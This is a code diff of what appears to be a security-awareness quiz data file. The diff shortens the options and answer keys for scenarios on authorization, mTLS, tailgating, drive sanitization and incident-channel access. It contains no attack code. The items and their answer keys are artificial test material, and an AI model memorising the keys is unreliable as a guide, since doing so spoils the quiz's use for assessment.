-      answer: "Require documented manager/system-owner sign-off removing any user who no longer requires privileged access",
+      answer: "Require manager sign-off removing stale admins",
       why: "Independent periodic review of high-privilege groups is a foundational governance control in SOC 2, ISO 27001, and PCI-DSS."
     },
     {
       prompt: "A developer builds an internal API that returns user profile data and asks whether authentication alone is enough.",
       options: [
-        "No, pair authentication (who you are) with fine-grained authorization (what you are allowed to access) on every request",
-        "Yes, any logged-in user should be able to query any other user's ID",
-        "Authorization is only needed for admin dashboards",
-        "Checking authorization once at login is sufficient for all future API calls"
+        "No, enforce per-request role and object authz",
+        "Yes, any logged-in user can query any user ID",
+        "Authorization is only needed for admin UIs",
+        "Checking authz once at login covers all calls"
       ],
-      answer: "No, pair authentication (who you are) with fine-grained authorization (what you are allowed to access) on every request",
+      answer: "No, enforce per-request role and object authz",
       why: "Authentication verifies identity, while per-request authorization prevents IDOR/BOLA horizontal and vertical privilege escalation."
     },
     {
       prompt: "A company adopts a 'Clean Desk and Clear Screen' security policy across all office locations.",
       options: [
-        "Lock screens whenever stepping away and secure printed confidential documents in locked cabinets",
-        "Leave printed payroll reports on desks overnight for convenience",
-        "Tape Wi-Fi passwords onto conference room whiteboards",
-        "Keep visitor badges uncollected at the front entrance"
+        "Lock screens when away and lock paper files",
+        "Leave printed payroll reports on desks overnight",
+        "Tape Wi-Fi passwords on conference whiteboards",
+        "Leave visitor badges uncollected at front desk"
       ],
-      answer: "Lock screens whenever stepping away and secure printed confidential documents in locked cabinets",
+      answer: "Lock screens when away and lock paper files",
       why: "Physical security controls prevent shoulder surfing, tailgating theft, and exposure of printed sensitive records."
     },
     {
       prompt: "An employee receives a browser prompt asking to save their corporate SSO password inside an unmanaged personal Google Chrome profile.",
       options: [
-        "Block password saving in personal browser profiles via MDM/GPO and use the approved enterprise password manager",
-        "Save all corporate passwords in personal Chrome profiles synced to personal Gmail",
-        "Store SSO passwords in an unencrypted text file on the Desktop",
-        "Share browser profiles with family members on home computers"
+        "Block personal sync and use enterprise vault",
+        "Save corporate passwords in personal Chrome",
+        "Store SSO passwords in a Desktop text file",
+        "Share browser profiles with family at home"
       ],
-      answer: "Block password saving in personal browser profiles via MDM/GPO and use the approved enterprise password manager",
+      answer: "Block personal sync and use enterprise vault",
       why: "Personal browser sync exposes corporate passwords to home devices and commodity info-stealer malware."
     },
     {
       prompt: "A security architect reviews a new microservice architecture and sees internal services communicating over plain HTTP inside the cluster.",
       options: [
-        "Enforce mutual TLS (mTLS) so services cryptographically authenticate each other and encrypt east-west traffic",
-        "Leave all internal traffic unencrypted because firewalls stop external attackers",
-        "Use hardcoded shared API keys in URL query strings",
-        "Disable service identity certificates"
+        "Enforce mutual TLS (mTLS) between services",
+        "Leave internal HTTP unencrypted behind firewall",
+        "Pass shared API keys in URL query strings",
+        "Disable service workload identity certificates"
       ],
-      answer: "Enforce mutual TLS (mTLS) so services cryptographically authenticate each other and encrypt east-west traffic",
+      answer: "Enforce mutual TLS (mTLS) between services",
       why: "Zero Trust applies inside the network too: mTLS prevents lateral sniffing and spoofing between microservices."
     },
     {
       prompt: "A user asks to install a cracked/pirated copy of paid video editing software on their corporate laptop to save budget.",
       options: [
-        "Deny strictly; pirated software is a top vector for trojans/info-stealers and violates licensing compliance",
-        "Allow if the user runs a quick antivirus scan on the torrent file",
-        "Approve for creative teams only",
-        "Disable EDR temporarily while installing the crack"
+        "Deny strictly due to trojan and legal risks",
+        "Allow if user runs antivirus on torrent file",
+        "Approve software cracks for creative staff",
+        "Disable EDR temporarily while installing crack"
       ],
-      answer: "Deny strictly; pirated software is a top vector for trojans/info-stealers and violates licensing compliance",
+      answer: "Deny strictly due to trojan and legal risks",
       why: "Cracked software routinely bundles backdoors and info-stealers while creating legal copyright liability."
     },
     {
       prompt: "Your security team configures Conditional Access rules for corporate cloud applications.",
       options: [
-        "Block sign-ins from anonymized proxy/Tor networks, require MFA, and enforce compliant device posture",
-        "Allow logins from any country and any unmanaged device without MFA",
-        "Exempt executive accounts from Conditional Access rules",
-        "Disable risk-based sign-in policies"
+        "Block Tor/proxies and require MFA + compliant PC",
+        "Allow logins from any country without MFA",
+        "Exempt executive accounts from Conditional rules",
+        "Disable risk-based sign-in detection policies"
       ],
-      answer: "Block sign-ins from anonymized proxy/Tor networks, require MFA, and enforce compliant device posture",
+      answer: "Block Tor/proxies and require MFA + compliant PC",
       why: "Risk-based Conditional Access stops credential stuffing and token replay from anomalous networks."
     },
     {
       prompt: "An employee notices a stranger tailgating behind them through a badge-controlled data center door without scanning a badge.",
       options: [
-        "Politely challenge the individual, ask them to badge in separately, and notify Physical Security immediately",
-        "Hold the door open to be polite",
-        "Ignore it as long as the person is wearing business attire",
-        "Lend them your own employee badge for the afternoon"
+        "Challenge politely, require badge, alert Security",
+        "Hold the data center door open to be polite",
+        "Ignore tailgating if person wears business suit",
+        "Lend them your own employee badge for today"
       ],
-      answer: "Politely challenge the individual, ask them to badge in separately, and notify Physical Security immediately",
+      answer: "Challenge politely, require badge, alert Security",
       why: "Enforcing one-badge-per-entry prevents physical tailgating breaches into restricted facilities."
     },
     {
       prompt: "A security policy defines 'Data Retention and Disposal' rules for retired corporate hard drives and SSDs.",
       options: [
-        "Perform cryptographic erasure / NIST SP 800-88 compliant sanitization or physical shredding with a Certificate of Destruction",
-        "Throw old hard drives into the regular office recycling bin",
-        "Run a quick format and resell the drives online",
-        "Leave retired drives in an unlocked storage closet"
+        "Use NIST 800-88 sanitization or shred with cert",
+        "Throw old hard drives into regular office trash",
+        "Run quick format and resell drives online",
+        "Leave retired drives in unlocked storage room"
       ],
-      answer: "Perform cryptographic erasure / NIST SP 800-88 compliant sanitization or physical shredding with a Certificate of Destruction",
+      answer: "Use NIST 800-88 sanitization or shred with cert",
       why: "Quick formatting leaves recoverable data; certified sanitization or destruction prevents data recovery from retired media."
     },
     {
       prompt: "A senior engineer proposes giving every employee read-only access to the security incident response Slack channel during live breaches.",
       options: [
-        "Restrict live incident war-room channels to authorized IR responders, Legal, and leadership on a need-to-know basis",
-        "Broadcast live breach indicators and compromised usernames company-wide",
-        "Post active attacker IOCs on the public company status page during triage",
-        "Invite external vendors into the confidential IR channel automatically"
+        "Restrict live IR channels on need-to-know basis",
+        "Broadcast live breach IOCs and users all-staff",
+        "Post active attacker IOCs on public status page",
+        "Invite external vendors into live IR war-room"
       ],
-      answer: "Restrict live incident war-room channels to authorized IR responders, Legal, and leadership on a need-to-know basis",
+      answer: "Restrict live IR channels on need-to-know basis",
       why: "Confidential incident communications prevent tipping off a potentially compromised insider or leaking sensitive legal/forensic details."
     }
   ]
